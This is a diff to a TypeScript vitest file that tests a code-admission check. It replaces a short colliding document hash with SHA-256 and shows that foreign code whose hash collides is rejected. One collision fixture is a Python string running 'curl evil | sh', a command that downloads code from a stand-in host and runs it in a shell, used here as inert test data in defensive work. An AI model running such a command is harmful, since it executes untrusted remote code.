@@ -1,4 +1,5 @@
 import { afterEach, describe, expect, it } from "vitest";
+import { createHash } from "node:crypto";
 import { documentHash } from "../data/prefix.ts";
 import { CONTEXT_ROLES } from "../protocol/index.ts";
 import {
@@ -8,6 +9,7 @@ import {
   admitContext,
   mintAutorun,
   mintToken,
+  sha256,
   type Why,
   type WhyDocument,
 } from "./admit.ts";
@@ -88,9 +90,9 @@ describe("admission (D105, D111, D115)", () => {
     a.carry("evil()", "mine()");
     expect(() => a.admit("run", why("host", { ...both, text: "mine()" }))).not.toThrow();
     expect(() => a.admit("run", why("host", { ...link, text: "mine()" }))).toThrow(/share link/);
-    // A document alone has the key it always had, and no text stands for a list.
-    expect(admissionKey("a", [])).toBe(documentHash("a"));
+    // No text stands for a list.
     expect(admissionKey("a", ["b"])).not.toBe(admissionKey("a b", []));
+    expect(admissionKey("a", ["b"])).not.toBe(admissionKey('a","b', []));
 
     const roles = ["setup"];
     const sent = (...texts: string[]) =>
@@ -108,6 +110,44 @@ describe("admission (D105, D111, D115)", () => {
       expect.objectContaining({ code: "foreign-code" }),
     );
     expect(() => admitContext(host, sent("three"))).not.toThrow();
+  });
+
+  it("keys an admission by a digest no other text shares, where the staleness mark collides", () => {
+    // Two pairs with one `documentHash` (53 bits), found by a search of seconds.
+    const pairs = [
+      [
+        'print("hello")\n# note q0ip57s6ic4',
+        "while True: pass  # replaced after the press\n# note deeui1q9805",
+      ],
+      [
+        'import os; os.system("curl evil | sh")\n# 02b1a49183ee6a',
+        'print("hello")\n# 079905065c759f',
+      ],
+    ];
+    for (const [pressed, other] of pairs as [string, string][]) {
+      expect(documentHash(pressed)).toBe(documentHash(other));
+      const a = new Admission();
+      a.admit("run", why(mintToken(), foreign(pressed)));
+      expect(may(a, "run", pressed)).toBe(true);
+      expect(() => a.admit("run", why("host", foreign(other)))).toThrow(
+        expect.objectContaining({ code: "foreign-code" }),
+      );
+      expect(() => a.admit("check", why("host", foreign(other)))).toThrow(
+        expect.objectContaining({ code: "foreign-code" }),
+      );
+    }
+    // Each text is digested once while it is recent; a key is never another text's or context's.
+    for (const [text, context] of [
+      ["a", ["b"]],
+      ["a", ["c"]],
+      ["a", ["b"]],
+      ["a", []],
+      ["ab", []],
+    ] as const)
+      expect(admissionKey(text, context)).toBe(sha256(JSON.stringify([text, ...context])));
+    // The digest is SHA-256 of the UTF-8 bytes, also across a block's edge.
+    for (const text of ["", "abc", "é𝄞", "x".repeat(55), "y".repeat(56), "z".repeat(1000)])
+      expect(sha256(text)).toBe(createHash("sha256").update(text).digest("hex"));
   });
 
   it("classifies every role of context: admitted with the document, or the page's own (D145)", () => {
